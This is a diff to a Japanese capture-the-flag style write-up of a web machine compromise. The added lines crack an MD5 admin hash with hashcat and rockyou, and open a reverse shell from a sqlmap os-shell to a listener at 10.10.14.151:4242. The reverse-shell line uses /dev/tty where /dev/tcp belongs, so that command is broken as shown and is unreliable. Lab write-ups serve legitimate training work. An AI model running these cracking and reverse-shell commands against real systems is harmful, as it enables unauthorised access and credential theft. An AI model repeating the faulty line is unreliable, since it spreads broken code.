@@ -87,6 +87,12 @@ if($_POST['username'] === 'admin' && md5($_POST['password']) === "2cb42f8734ea60
 
 [MD5のレインボーテーブルを引けるサイト](https://md5.gromweb.com/?md5=2cb42f8734ea607eefed3b70af13bbd3)で上記ハッシュ値を検索すると、```qwerty789```と分かった。
 
+下記コマンドでも探索可能。
+```
+$ echo '2cb42f8734ea607eefed3b70af13bbd3' >hash
+$ hashcat -a 0 -m 0 hash /usr/share/wordlists/rockyou.txt
+```
+
 ## Foothold
 
 Webサイトにログインすると、検索窓くらいしかない。
@@ -123,7 +129,11 @@ Parameter: search (GET)
 シェルはとれたものの使いにくいので、下記を実行する。
 
 ```
-python3 -c'import pty;pty.spawn("/bin/bash")'
+// Attacker
+$ nc -nvlp 4242
+
+// Victim
+os-shell> bash -c "bash -i >& /dev/tty/10.10.14.151/4242 0>&1"
 ```
 
 
